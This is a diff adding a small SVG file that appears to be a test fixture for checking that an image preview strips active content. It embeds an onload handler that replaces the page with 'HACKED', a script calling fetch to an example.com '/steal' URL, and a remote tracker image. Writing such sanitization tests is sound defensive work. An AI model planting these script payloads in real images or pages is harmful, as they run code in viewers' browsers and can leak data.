@@ -1,0 +1,7 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="200" height="200" viewBox="0 0 200 200" onload="document.body.innerHTML='HACKED'">
+  <!-- Test file: none of the script below should run in the preview. -->
+  <script>document.body.style.background = 'red'; fetch('https://example.com/steal');</script>
+  <image href="https://example.com/tracker.png" width="10" height="10"/>
+  <circle cx="100" cy="100" r="80" fill="none" stroke="#3a7" stroke-width="12"/>
+  <text x="100" y="108" text-anchor="middle" font-size="20" fill="#3a7">safe</text>
+</svg>
